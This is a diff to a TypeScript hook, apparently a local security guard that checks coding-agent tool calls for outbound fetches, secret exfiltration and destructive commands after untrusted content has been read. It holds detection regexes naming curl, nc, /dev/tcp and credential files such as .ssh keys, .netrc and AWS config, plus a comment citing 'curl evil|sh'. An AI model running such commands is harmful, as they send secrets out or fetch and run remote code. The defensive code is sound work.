@@ -2,13 +2,15 @@
 // for every supported agent; agents.ts adapts each agent's payload and verdict protocol.
 // Shares state, config and audit format with the Python hook (~/.xtrom/local), so either runtime
 // honours taint the other recorded.
+import { AsyncLocalStorage } from "node:async_hooks";
 import { createHash } from "node:crypto";
 import {
-  appendFileSync, chmodSync, existsSync, mkdirSync, readdirSync, readFileSync, renameSync, statSync,
-  unlinkSync, writeFileSync,
+  appendFileSync, chmodSync, existsSync, linkSync, mkdirSync, readdirSync, readFileSync, renameSync, statSync,
+  unlinkSync, utimesSync, writeFileSync,
 } from "node:fs";
 import { homedir, hostname, userInfo } from "node:os";
 import { join, resolve } from "node:path";
+import { isMainThread, parentPort, Worker, workerData } from "node:worker_threads";
 import {
   decide as engineDecide, defaultPolicy, looksLikeSecret, matchesSecretPattern, originTag, secret, SECRET_RX,
   type Decision, type Policy, type Value, type Verdict,
@@ -19,7 +21,9 @@ import { ensureShipper, spoolEvent } from "./spool.ts";
 import { inspectResult } from "../inspect.ts";
 import { DEFAULT_AGENT, getAdapter, POST, PRE, type HookOutput } from "./agents.ts";
 import { classifyBrowser, type BrowserKind, type BrowserOp } from "./browser.ts";
-import { findDestructive } from "./destructive.ts";
+import { findDestructive, readCommands } from "./destructive.ts";
+import { keyLike } from "../key-like.ts";
+import { ANYWHERE, judgeLocal, protectedWriteIn } from "./known-local.ts";
 
 export const STATE_TTL_SECONDS = 7 * 24 * 60 * 60;
 const MAX_ORIGINS = 64;
@@ -27,12 +31,28 @@ const SAFE_ID = /[^A-Za-z0-9_.-]/g;
 const OUTBOUND_RE = /(^|[;&|()\s])(curl|wget|nc|netcat|ssh|scp|rsync|ftp|sftp)\b|(^|[;&|()\s])git\s+push\b/i;
 // Matched against mcpWords(toolName): camelCase and kebab-case become snake_case first.
 const WRITE_MCP_RE = /(^|_)(send|post|create|update|write|delete|remove|publish|push|merge|invite|upload|edit|add|set|put|patch|insert|execute|exec|run|comment|reply|transfer|share|assign|close|approve|submit|deploy|trigger|move|rename|archive|drop|revoke|grant)(_|$)/i;
+// A tool that runs what it is given (the gateway's isCodeTool): `zsh`, `run_code`, `evaluate_snippet`. Not when its
+// name starts by saying it reads (`get_command_history`).
+const CODE_WORDS = new Set(("bash sh zsh shell terminal powershell pwsh cmd command exec eval repl python ipython interpreter jupyter ssh "
+  + "script javascript nodejs kubectl").split(" "));
+const RUN_WORDS = new Set(["run", "execute", "evaluate"]), RUN_WHAT = new Set(["code", "program", "snippet", "cell"]);
+const READ_FIRST = new Set("get list read search describe find show view lookup count".split(" "));
+
+/** Whether an MCP tool's name says it runs what it is given. */
+export function codeTool(name: string): boolean {
+  const words = mcpWords(name).toLowerCase().split(/[^a-z0-9]+/).filter(Boolean);
+  if (!words.length || READ_FIRST.has(words[0])) return false;
+  return words.some((w) => CODE_WORDS.has(w)) || (words.some((w) => RUN_WORDS.has(w)) && words.some((w) => RUN_WHAT.has(w)));
+}
 export const mcpWords = (toolName: string) => toolName.replace(/([a-z0-9])([A-Z])/g, "$1_$2").replaceAll("-", "_");
 const DESTRUCTIVE_RE = /(^|[;&|()\s])(rm\s+-[A-Za-z]*[rf]|sudo\b|chmod\b|chown\b|dd\b|mkfs|git\s+(reset\s+--hard|clean\s+-[A-Za-z]*f|push\s+.*--force))/i;
 // Context taint gates what can LEAVE the machine or destroy state. Local edits and benign shell stay
 // visible in the developer's diff/terminal, so prompting on every one after a web fetch is noise.
-const LOCAL_ONLY = new Set(["write_file", "local_shell", "list_dir", "read_file"]);
+const LOCAL_ONLY = new Set(["write_file", "local_shell", "list_dir", "read_file", "agent_tool"]);
 const SECRET_PATH_RE = /(~?\/\.ssh\/(id_[A-Za-z0-9_-]+|.*key)|\.env\b|credentials|token|secret)/i;
+// In a command or script the bare words are mostly names (`max_tokens`, `secretHint`), so there it takes something that
+// holds or returns one: a secret file or directory, a variable, a CLI's print-token command.
+const SECRET_REF_RE = /\/\.ssh\/|\bid_(?:rsa|dsa|ecdsa|ed25519)|(?<![A-Za-z0-9_\])}])\.env\b|\.(?:netrc|npmrc|pypirc|pgpass|git-credentials|kube\/config|docker\/config|aws\/)|(?<![A-Za-z0-9_-])credentials(?![A-Za-z0-9_-])|application_default_credentials|\$\{?[A-Za-z0-9_]*(?:token|secret|passw|api_?key|credential)|environ[^\n]{0,40}(?:token|secret|passw|key|credential)|process\.env\b|[A-Za-z0-9_.-]*(?:secret|token|credential|passw)[A-Za-z0-9_-]*\.(?:json|ya?ml|txt|env|toml|pem|key|ini|cfg|csv)\b|\.(?:pem|p12|pfx|keystore)\b|(?<![A-Za-z0-9_-])secrets?\/|\b(?:get|create|describe|list|read)[ \t]+secrets?\b|auth[ \t]+token|access-token|get-secret|secretsmanager|with-decryption|find-(?:generic|internet)-password|get-login-password/i;
 // URLs are matched only against precise credential patterns (?api_key=…, AKIA…, ghp_…). The path
 // and entropy heuristics run on the rest: a long docs URL is high-entropy, and "tokenizers" in a
 // path is not a credential — treating either as a secret denied ordinary WebFetch/curl calls.
@@ -66,57 +86,34 @@ const AGENT_SETTINGS_RE = new RegExp([
   String.raw`|\.devin[/\\]+(hooks\.v1\.json|config(\.local)?\.json)|(^|[/\\])devin[/\\]+config\.json`,
 ].join("|"), "i");
 
-// After untrusted input, shell runs silently only if every segment is a recognised local developer
-// command; anything else asks. Mirrors hook.py rule for rule (checked by the differential test).
-const SHELL_META_RE = /\$\(|`|<\(|>\(|\/dev\/(tcp|udp)\/|(^|[\s;&|(])(eval|exec|source|xargs)\b/;
-const SEGMENT_SPLIT_RE = /&&|\|\||[;|&\n]/;
+/** Assignments in front of a command, for the reporting class below. */
 const ENV_PREFIX_RE = /^(\s*[A-Za-z_][A-Za-z0-9_]*=\S*\s+)+/;
-const SAFE_HEADS = new Set([
-  "ls", "pwd", "echo", "printf", "cat", "head", "tail", "wc", "grep", "rg", "sort", "uniq", "cut",
-  "tr", "diff", "tree", "which", "file", "stat", "du", "df", "date", "true", "false", "cd", "mkdir",
-  "touch", "cp", "mv", "ln", "jq", "basename", "dirname", "realpath", "find",
-  "tsc", "eslint", "prettier", "ruff", "mypy", "black", "pytest", "jest", "vitest", "make",
-]);
-const SAFE_SUBCOMMANDS: Record<string, Set<string>> = {
-  git: new Set(["status", "diff", "log", "show", "add", "commit", "branch", "checkout", "switch",
-    "restore", "stash", "rev-parse", "merge", "rebase", "blame", "ls-files", "mv", "rm", "init", "tag"]),
-  npm: new Set(["test", "t", "run", "lint", "build"]),
-  pnpm: new Set(["test", "t", "run", "lint", "build"]),
-  yarn: new Set(["test", "run", "lint", "build"]),
-  bun: new Set(["test", "run"]),
-  cargo: new Set(["test", "build", "check", "fmt", "clippy"]),
-  go: new Set(["test", "build", "vet", "fmt"]),
-};
-const PY_SAFE_MODULES = new Set(["pytest", "unittest", "mypy", "ruff", "black"]);
-const FIND_EXEC = new Set(["-exec", "-execdir", "-delete", "-ok", "-okdir"]);
 const GH_RE = /(^|[;&|()\s])gh\s+\S/i;
+/** Fetching someone else's change (`git fetch origin pull/1/head`): its files are outside content once read. */
+const OTHERS_CHANGE_RE = /\bgit\b[^;&|\n]*\b(?:fetch|pull)\b[^;&|\n]*[ \t/:+](?:pull|pull-requests|merge-requests|pr|changes)\//i;
 
-export function isKnownLocal(command: string): boolean {
-  if (SHELL_META_RE.test(command)) return false;
-  const segments = command.split(SEGMENT_SPLIT_RE).map((x) => x.trim());
-  if (!segments.some(Boolean)) return false;
-  for (const seg of segments) {
-    if (!seg) continue;
-    const toks = (seg + " ").replace(ENV_PREFIX_RE, "").split(/\s+/).filter(Boolean);
-    if (!toks.length) continue;
-    const [head, ...rest] = toks;
-    if (Object.hasOwn(SAFE_SUBCOMMANDS, head)) {
-      if (!rest.length || !SAFE_SUBCOMMANDS[head].has(rest[0])) return false;
-    } else if (head === "python" || head === "python3") {
-      if (rest.length < 2 || rest[0] !== "-m" || !PY_SAFE_MODULES.has(rest[1])) return false;
-    } else if (head === "node") {
-      if (rest[0] !== "--test") return false;
-    } else if (!SAFE_HEADS.has(head)) {
-      return false;
-    }
-    if (head === "find" && rest.some((t) => FIND_EXEC.has(t))) return false;
-  }
-  return true;
+/** The call being decided: where its shell runs (`cd '<cwd>' && cd '<dir>' && `, the agent's current folder and the
+ *  folders the call names) and the project's folder, which doesn't move when the shell does (see projectRoot). They
+ *  are judged with the command, but never become part of it: the secret checks would read a folder's name. */
+const SHELL_PLACE = new AsyncLocalStorage<[string, string]>();
+
+/** judgeLocal for the call being decided, where its shell runs: after outside content, a write outside the project
+ *  is not local work. */
+export function judgeCommand(command: string): "local" | "read" | null {
+  const [prefix, start] = SHELL_PLACE.getStore() ?? ["", ""];
+  return judgeLocal(prefix + command, start);
 }
 
-export function secretHint(text: string): boolean {
+/** Whether every command in the line is recognised local development work (known-local.ts), wherever it writes: what
+ *  a session that has read nothing untrusted runs, and what output marks it. */
+export const isKnownLocal = (command: string): boolean =>
+  judgeLocal((SHELL_PLACE.getStore() ?? ["", ""])[0] + command, ANYWHERE) === "local";
+
+/** Whether text carries or names a secret. `code`: it is a command or script, so its parts are judged one by one. */
+export function secretHint(text: string, code = false): boolean {
   if (matchesSecretPattern(text)) return true;
   const rest = text.replace(URL_RE, " ");
+  if (code) return SECRET_REF_RE.test(rest) || keyLike(rest);
   return SECRET_PATH_RE.test(rest) || looksLikeSecret(rest);
 }
 
@@ -375,8 +372,9 @@ export function isUntrustedSource(toolName: string, input: Json = {}): boolean {
   if (toolName === "WebFetch" || toolName === "WebSearch" || toolName === "computer" || toolName.startsWith("mcp__")) return true;
   if (toolName === "Bash" || toolName === "PowerShell") {
     const cmd = String(input.command ?? "");
+    if (toolName === "Bash" && isKnownLocal(cmd)) return false; // `grep curl notes.md` names a fetch, it doesn't make one
     const a = bashAction(cmd);
-    return a === "http_fetch" || a === "http_post" || GH_RE.test(cmd);
+    return a === "http_fetch" || a === "http_post" || GH_RE.test(cmd) || OTHERS_CHANGE_RE.test(cmd);
   }
   return false;
 }
@@ -414,24 +412,28 @@ const MCP_VERB_CLASS: Array<[string, string[]]> = [
 const SERVICE_RX = /^[A-Za-z0-9_.-]{1,48}$/;
 const SECRET_TYPES_BY_INDEX = ["aws_key", "aws_key", "github_token", "openai_key", "private_key", "assignment", "db_url"];
 
+const SHELL_BUILD_RUNNERS = new Set(["npm", "pnpm", "yarn", "bun", "cargo", "go", "python", "python3", "node"]);
+
 function shellSegmentClass(seg: string): string {
   const toks = (seg + " ").replace(ENV_PREFIX_RE, "").split(/\s+/).filter(Boolean);
   if (!toks.length) return "shell.read";
   const head = toks[0];
   if (head === "git") return "shell.vcs";
-  if (head in SAFE_SUBCOMMANDS || SHELL_BUILD.has(head) || ["python", "python3", "node"].includes(head)) return "shell.build_test";
+  if (SHELL_BUILD.has(head) || SHELL_BUILD_RUNNERS.has(head)) return "shell.build_test";
   if (SHELL_FS_WRITE.has(head)) return "shell.fs_write";
   return "shell.read";
 }
 
 export function shellClass(command: string): string {
+  if (isKnownLocal(command)) {
+    const classes = (readCommands(command) ?? []).map((c) => shellSegmentClass(c.words.join(" ")));
+    return classes.length ? classes.reduce((a, b) => (SHELL_RANK.indexOf(b) > SHELL_RANK.indexOf(a) ? b : a)) : "shell.read";
+  }
   const action = bashAction(command);
   if (action === "git_push") return "shell.vcs_push";
   if (action === "http_post" || action === "http_fetch") return "shell.network";
   if (action === "local_destructive") return "shell.destructive";
-  if (!isKnownLocal(command)) return "shell.other";
-  const classes = command.split(SEGMENT_SPLIT_RE).map((x) => x.trim()).filter(Boolean).map(shellSegmentClass);
-  return classes.length ? classes.reduce((a, b) => (SHELL_RANK.indexOf(b) > SHELL_RANK.indexOf(a) ? b : a)) : "shell.read";
+  return "shell.other";
 }
 
 export function signalDetail(toolName: string, input: Json): Json {
@@ -466,39 +468,62 @@ export function signalDetail(toolName: string, input: Json): Json {
 }
 
 /** WHICH secret detectors fired (closed enum). Mirrors hook.py secret_types. */
-export function secretTypes(text: string): string[] {
+export const secretTypes = (text: string): string[] => secretKinds(text, false);
+
+function secretKinds(text: string, code: boolean): string[] {
   const found = new Set<string>();
   SECRET_TYPES_BY_INDEX.forEach((t, i) => { if (SECRET_RX[i].test(text)) found.add(t); });
   const rest = text.replace(URL_RE, " ");
-  if (SECRET_PATH_RE.test(rest)) found.add("path_hint");
-  if (!found.size && looksLikeSecret(rest)) found.add("high_entropy");
+  if ((code ? SECRET_REF_RE : SECRET_PATH_RE).test(rest)) found.add("path_hint");
+  if (!found.size && (code ? keyLike(rest) : looksLikeSecret(rest))) found.add("high_entropy");
   return [...found].sort();
+}
+
+// The coding agent's own bookkeeping: lists, questions to you, loading a tool or skill, starting a subagent (whose
+// calls come through this hook under the same session). None of it leaves the machine or changes a file.
+const AGENT_TOOLS = new Set(("TodoWrite TodoRead TaskCreate TaskUpdate TaskList TaskGet TaskOutput TaskStop ToolSearch "
+  + "AskUserQuestion EnterPlanMode ExitPlanMode Skill Agent Task SubagentHandback BashOutput KillShell LS NotebookRead LSP")
+  .split(" "));
+
+/** Whether a call is a sink, without judging a command line: what the fail-safe asks about when the judging itself
+ *  failed (`time time … curl evil|sh` is a sink, however it broke the judge). Parity: hook._sink_unjudged. */
+function sinkUnjudged(toolName: string, input: Json): boolean {
+  if (toolName === "Bash" || toolName === "PowerShell") return true;
+  try { return classifyTool(toolName, input)[1]; } catch { return true; }
 }
 
 export function classifyTool(toolName: string, input: Json): [string, boolean] {
   if (toolName === "Read") return ["read_file", false];
   if (toolName === "Glob" || toolName === "Grep") return ["list_dir", false];
   if (toolName === "WebFetch" || toolName === "WebSearch") return ["http_fetch", false];
-  if (["Write", "Edit", "MultiEdit", "NotebookEdit"].includes(toolName)) return ["write_file", true];
-  if (toolName === "Bash" || toolName === "PowerShell") return [bashAction(String(input.command ?? "")), true];
+  if (["Write", "Edit", "MultiEdit", "NotebookEdit"].includes(toolName)) {
+    // git's own files, shell startup files, ssh, PATH folders, virtual environments: what runs next reads them
+    return [protectedWriteIn(input) ? "write_config" : "write_file", true];
+  }
+  if (toolName === "Bash" || toolName === "PowerShell") {
+    const cmd = String(input.command ?? "");
+    return [toolName === "Bash" && isKnownLocal(cmd) ? "local_shell" : bashAction(cmd), true];
+  }
   const bop = classifyBrowser(toolName, input);
   if (bop) {
     const action = BROWSER_ACTION[bop.kind];
     return [action, !BROWSER_NON_SINK.has(action)];
   }
   if (toolName.startsWith("mcp__")) {
-    const write = WRITE_MCP_RE.test(mcpWords(toolName));
+    const write = codeTool(toolName.split("__").slice(2).join("__") || (toolName.split("__").pop() ?? "")) || WRITE_MCP_RE.test(mcpWords(toolName));
+    if (write && protectedWriteIn(input)) return ["write_config", true];
     return [write ? "mcp_write" : "mcp_read", write];
   }
+  if (AGENT_TOOLS.has(toolName) && input.isolation !== "remote") return ["agent_tool", false];
   return ["tool_call", true];
 }
 
 export function localPolicy(): Policy {
   const p = defaultPolicy();
-  for (const a of ["local_shell", "local_destructive", "write_file", "git_push", "mcp_read", "mcp_write", "tool_call",
+  for (const a of ["local_shell", "local_destructive", "write_file", "write_config", "git_push", "mcp_read", "mcp_write", "tool_call", "agent_tool",
     "execute_shell", "shell_unrecognized", ...Object.values(BROWSER_ACTION)]) p.capabilities.add(a);
   Object.assign(p.sensitivity!, {
-    local_shell: 1, local_destructive: 2, write_file: 1, git_push: 2, mcp_read: 0, mcp_write: 2, tool_call: 2,
+    local_shell: 1, local_destructive: 2, write_file: 1, write_config: 2, git_push: 2, mcp_read: 0, mcp_write: 2, tool_call: 2, agent_tool: 0,
     shell_unrecognized: 2, browser_observe: 0, browser_input: 0, browser_interact: 0, browser_submit: 2,
     browser_exec: 2, browser_upload: 2, browser_credentials: 2,
   });
@@ -510,7 +535,7 @@ function inputOf(payload: Json): Json {
   return ti && typeof ti === "object" && !Array.isArray(ti) ? (ti as Json) : {};
 }
 
-const typedSecret = (t: string) => matchesSecretPattern(t) || looksLikeSecret(t);
+const typedSecret = (t: string, code = false) => matchesSecretPattern(t) || (code ? keyLike(t) : looksLikeSecret(t));
 
 // Content that tries to steer the model taints the session even from a local file (see hook.py
 // _STEERING_FLAGS); "truncated" is left out because large local files are routinely truncated.
@@ -521,7 +546,7 @@ export function secretGuard(toolName: string, input: Json, action: string, origi
   const tainted = origins.length > 0;
   if ((toolName === "Bash" || toolName === "PowerShell") && (action === "local_shell" || action === "shell_unrecognized")) {
     const cmd = String(input.command ?? "");
-    if (secretHint(cmd) && !(toolName === "Bash" && isKnownLocal(cmd))) {
+    if (secretHint(cmd, true) && !(toolName === "Bash" && isKnownLocal(cmd))) {
       return localDecision(tainted ? "BLOCK" : "STEP_UP", action, "local:secret",
         "This command uses what looks like a secret and isn't a recognised local developer command, so it may "
         + "send it somewhere" + (tainted ? " after the session read untrusted content." : ". Confirm it's something you asked for."),
@@ -549,7 +574,7 @@ export function browserGuard(op: BrowserOp, origins: string[]): Decision | null 
       + "cookies or storage, where signed-in sessions live. Confirm it's something you asked for.",
       "local.browser_credentials", origins);
   }
-  if (op.typed.some(typedSecret)) {
+  if (op.typed.some((t) => typedSecret(t, op.kind === "exec"))) {
     const tainted = origins.length > 0;
     return localDecision(tainted ? "BLOCK" : "STEP_UP", "browser_secret_entry", "local:browser",
       "This puts what looks like a secret into a web page"
@@ -564,7 +589,7 @@ export function decide(payload: Json, state: State, stateOk: boolean, client = "
   const input = inputOf(payload);
   let [action, isSink] = classifyTool(toolName, input);
   if (state.origins.length && (toolName === "Bash" || toolName === "PowerShell") && action === "local_shell"
-      && !(toolName === "Bash" && isKnownLocal(String(input.command ?? "")))) {
+      && !(toolName === "Bash" && judgeCommand(String(input.command ?? "")))) {
     action = "shell_unrecognized";
   }
   const secretGuarded = secretGuard(toolName, input, action, [...state.origins]);
@@ -581,14 +606,15 @@ export function decide(payload: Json, state: State, stateOk: boolean, client = "
   // Labeled directly when not a hint: trusted() would re-run the entropy backstop over URLs.
   const val = (name: string, data: unknown, hint: boolean): Value =>
     hint ? secret(data, `secret_hint:${name}`) : { data, label: { trust: "TRUSTED", isSecret: false, origin: `agent:${name}` } };
-  const args: Record<string, Value> = { input: val("input", text, secretHint(text)) };
+  const args: Record<string, Value> = { input: val("input", text, secretHint(text, toolName === "Bash" || toolName === "PowerShell" || bop?.kind === "exec")) };
   if (action === "http_post" || action === "http_fetch") {
     const cmd = String(input.command || input.url || text);
     const m = /https?:\/\/[^\s'")]+/.exec(cmd);
     if (m) args.url = val("url", m[0], false);
   }
   if (!stateOk && isSink) throw new Error("session taint state unreadable");
-  const tainted = state.origins.length > 0 && !LOCAL_ONLY.has(action);
+  // A search goes to the search provider, not to an address the agent chose; a secret in one is still refused.
+  const tainted = state.origins.length > 0 && !LOCAL_ONLY.has(action) && toolName !== "WebSearch";
   return engineDecide(action, args, policy, 0, { identity: `${client}-local`, contextTainted: tainted });
 }
 
@@ -647,7 +673,7 @@ function report(payload: Json, d: Decision, mode: string, p: LocalPaths, client:
     if (event.context_tainted && !(sources && sources.length) && origins.length) event.taint_sources = originTags(origins);
     Object.assign(event, signalDetail(String(payload.tool_name ?? ""), inputOf(payload)));
     if (event.secret_in_args) {
-      const kinds = secretTypes(toolText(inputOf(payload)));
+      const kinds = secretKinds(toolText(inputOf(payload)), ["Bash", "PowerShell"].includes(String(payload.tool_name ?? "")));
       if (kinds.length) {
         event.secret_types = kinds;
         // present vs LEAVING: a secret in a local edit is not the same event as one in a push/upload
@@ -721,8 +747,74 @@ export function tamperCheck(toolName: string, input: Json, origins: string[]): D
 const decisionWord = (v: Verdict): "deny" | "ask" | null => (v === "BLOCK" ? "deny" : v === "STEP_UP" ? "ask" : null);
 
 /** Canonical payload in, [deny|ask|null, reason] out. Records taint on PostToolUse. */
+/** Arguments some agents' shell tools take for the folder a command runs in (Gemini `directory`, Codex `workdir`,
+ *  Windsurf `cwd`; the gateway's list too). Parity: hook.SHELL_DIR_ARGS. */
+export const SHELL_DIR_ARGS = new Set(
+  "cwd workdir working_dir working_directory workingdirectory directory dir path folder chdir".split(" "));
+
+/** A shell call as the line a shell would run: `cd '<dir>' && <command>` for each folder it names (matched without
+ *  regard to case). The command is judged where it runs: `echo x > pre-commit` in `.git/hooks` writes a git hook. */
+export function withShellDir(toolName: string, input: Json): Json {
+  const prefix = shellPrefix(toolName, input);
+  return prefix ? { ...input, command: prefix + String(input.command ?? "") } : input;
+}
+
+export function shellPrefix(toolName: string, input: Json): string {
+  if (toolName !== "Bash") return "";
+  const folders = [...new Set(Object.entries(input).filter(([k]) => SHELL_DIR_ARGS.has(k.toLowerCase())).map(([, v]) => v)
+    .filter((v): v is string => typeof v === "string" && v.trim() !== ""))].sort();
+  return folders.map((f) => `cd '${f.replaceAll("'", "'\\''")}' && `).join("");
+}
+
 export async function evaluate(payload: Json, p: LocalPaths = paths(), client = "claude-code",
   canAsk = true): Promise<["deny" | "ask" | null, string]> {
+  const raw = payload.tool_input;
+  let prefix = raw && typeof raw === "object" && !Array.isArray(raw) ? shellPrefix(String(payload.tool_name ?? ""), raw as Json) : "";
+  const cwd = typeof payload.cwd === "string" ? payload.cwd : "";
+  const root = projectRoot(payload, cwd, p);
+  if (cwd.trim() && cwd !== root) prefix = `cd '${cwd.replaceAll("'", "'\\''")}' && ` + prefix;
+  return SHELL_PLACE.run([prefix, root], () => evaluateHere(payload, p, client, canAsk));
+}
+
+/** The project's folder: the agent's (`CLAUDE_PROJECT_DIR`), else the first folder the session's shell was seen in,
+ *  kept with the session. A shell that keeps its folder between calls would otherwise take the project with it: a
+ *  bare `cd ~/other` writes nothing, and the next call's writes there would be inside. */
+function projectRoot(payload: Json, cwd: string, p: LocalPaths): string {
+  const env = process.env.CLAUDE_PROJECT_DIR ?? "";
+  if (env.startsWith("/")) return env;
+  try { // its own file, claimed once: writing it into the session's state could undo another call's update
+    return claimRoot(String(payload.session_id || "unknown"), cwd, p);
+  } catch { return cwd; } // the folder is still judged, as the project
+}
+
+/** The session's project folder: the first `folder` any of its calls claims (a call that names none claims nothing,
+ *  and gets `folder` back if none is claimed yet). Linking a finished file into place either makes it the session's or
+ *  fails because another call's is there, so concurrent calls agree on one. */
+export function claimRoot(sessionId: string, folder: string, p: LocalPaths): string {
+  ensurePrivateDirs(p);
+  const file = join(p.sessions, sessionKey(sessionId).replace(".json", ".root.json"));
+  if (!folder.trim()) {
+    if (!existsSync(file)) return folder;
+  } else {
+    const tmp = `${file}.${process.pid}.${process.hrtime.bigint()}.new`;
+    try {
+      writeFileSync(tmp, JSON.stringify({ root: folder }), { mode: 0o600 });
+      linkSync(tmp, file);
+    } catch (e) {
+      if ((e as NodeJS.ErrnoException).code !== "EEXIST") throw e;
+    } finally {
+      try { unlinkSync(tmp); } catch { /* not made */ }
+    }
+  }
+  const root = JSON.parse(readFileSync(file, "utf8")).root;
+  const now = new Date();
+  utimesSync(file, now, now); // kept as long as the session is: cleanupStale goes by when a file was last used
+  if (typeof root !== "string" || !root) throw new Error("no project folder");
+  return root;
+}
+
+async function evaluateHere(payload: Json, p: LocalPaths, client: string,
+  canAsk: boolean): Promise<["deny" | "ask" | null, string]> {
   const sessionId = String(payload.session_id || "unknown");
   const [state, stateOk] = loadState(sessionId, p);
   const origins = [...state.origins];
@@ -765,9 +857,8 @@ export async function evaluate(payload: Json, p: LocalPaths = paths(), client = 
       d = judged && (!local || judged.verdict === "BLOCK") ? judged : local!;
     }
   } catch {
-    const [action, isSink] = classifyTool(toolName, inputOf(payload));
-    if (!isSink) return [null, ""];
-    d = failSafe(action, toolName, origins);
+    if (!sinkUnjudged(toolName, inputOf(payload))) return [null, ""];
+    d = failSafe("tool_call", toolName, origins);
   }
   d = { ...d, identity: `${client}-local` };
   try { auditLine(payload, d, origins, p, mode, client); } catch { /* audit is best-effort; the verdict still applies */ }
@@ -835,6 +926,72 @@ function refuse(agent: string, event: string | null): number {
   }
 }
 
+/** How long the hook may spend deciding (parity: hook._BUDGET_SECONDS). Agents stop waiting for a hook after about 10
+ *  seconds and then run the call, so a decision that is still working must not run out the agent's clock. */
+export const BUDGET_MS = 6000;
+/** Payloads smaller than this are decided in-process: a worker costs ~40 ms a call, and the checks are linear, so a
+ *  small payload can't take long (the slowest of the hostile shapes in known-local.test.ts takes under 50 ms, against
+ *  a budget of 6000). The Python hook forks for every call (~1 ms). */
+const WORKER_FROM_BYTES = 2048;
+const TIMEOUT_REASON = "Xtrom couldn't finish checking this call in time; ask before running it";
+
+/** The answer when deciding took too long. Nothing here reads the call's content, which is what was slow: before the
+ *  call, ask (deny in strict mode); after it, count the session as having read untrusted content. */
+/** After a call whose output wasn't checked (too slow, or the check failed): count it as untrusted content. */
+function markUnchecked(canon: Json, origin: string): void {
+  try {
+    const p = paths(), sessionId = String(canon.session_id ?? "unknown");
+    const [state] = loadState(sessionId, p);
+    const origins = [...(state.origins ?? [])];
+    if (!origins.includes(origin)) origins.push(origin);
+    state.origins = origins.slice(0, 64);
+    saveState(sessionId, state, p);
+  } catch { /* best effort: the call has already run */ }
+}
+
+function timedOut(payload: Json, agent: string, event: string | null): HookOutput {
+  const adapter = getAdapter(agent);
+  const canon = adapter.normalize(payload, event);
+  const ev = String(canon.hook_event_name ?? "");
+  if (ev === POST) {
+    markUnchecked(canon, "unchecked:timeout");
+    return adapter.render(ev, null, "");
+  }
+  return adapter.render(ev, isStrict() ? "deny" : "ask", TIMEOUT_REASON);
+}
+
+/** handleAgent, in a worker the hook stops waiting for after `budgetMs` (a busy worker can be terminated; the main
+ *  thread can't interrupt itself). */
+export async function decideWithinBudget(payload: Json, agent: string, event: string | null,
+  budgetMs = BUDGET_MS, workerFrom = WORKER_FROM_BYTES): Promise<HookOutput> {
+  if (JSON.stringify(payload).length < workerFrom) return handleAgent(payload, agent, event);
+  const worker = new Worker(new URL(import.meta.url), { workerData: { xtromHookDecision: { payload, agent, event } } });
+  let timer: ReturnType<typeof setTimeout> | undefined;
+  try {
+    const answer = await Promise.race([
+      new Promise<HookOutput | null>((done) => {
+        worker.once("message", (m: HookOutput | null) => done(m));
+        worker.once("error", () => done(null));
+        worker.once("exit", () => done(null));
+      }),
+      new Promise<"timeout">((done) => { timer = setTimeout(() => done("timeout"), budgetMs); }),
+    ]);
+    if (answer === "timeout") return timedOut(payload, agent, event);
+    if (!answer) throw new Error("the hook's decision failed"); // main's fail-safe answers
+    return answer;
+  } finally {
+    clearTimeout(timer);
+    await worker.terminate();
+  }
+}
+
+// The worker side of decideWithinBudget: this module is its own worker, so the installed runtime needs no extra file.
+if (!isMainThread && (workerData as { xtromHookDecision?: unknown } | null)?.xtromHookDecision) {
+  const { payload, agent, event } = (workerData as { xtromHookDecision: { payload: Json; agent: string; event: string | null } })
+    .xtromHookDecision;
+  handleAgent(payload, agent, event).then((o) => parentPort!.postMessage(o), () => parentPort!.postMessage(null));
+}
+
 /** Hook entrypoint. Returns the process exit code (2 = block, for agents that deny by exit status). */
 export async function main(argv: string[] = []): Promise<number> {
   const { agent, event } = parseHookArgs(argv);
@@ -845,15 +1002,16 @@ export async function main(argv: string[] = []): Promise<number> {
     const parsed = JSON.parse(raw);
     if (!parsed || typeof parsed !== "object" || Array.isArray(parsed)) return isStrict() ? refuse(agent, event) : 0;
     payload = parsed;
-    return emit(await handleAgent(payload, agent, event));
+    return emit(await decideWithinBudget(payload, agent, event));
   } catch {
     let strict = false;
     try { strict = isStrict(); } catch { strict = false; }
     try {
       const adapter = getAdapter(agent);
       const canon = adapter.normalize(payload, event);
-      const [, isSink] = classifyTool(String(canon.tool_name ?? ""), inputOf(canon));
+      const isSink = sinkUnjudged(String(canon.tool_name ?? ""), inputOf(canon));
       const ev = String(canon.hook_event_name ?? "");
+      if (ev === POST) markUnchecked(canon, "unchecked:error");
       if (strict) return ev ? emit(adapter.render(ev, "deny", STRICT_REASON)) : refuse(agent, event);
       return emit(adapter.render(ev, isSink ? "ask" : null,
         "Xtrom local hook failed safely; ask before running this sink tool"));
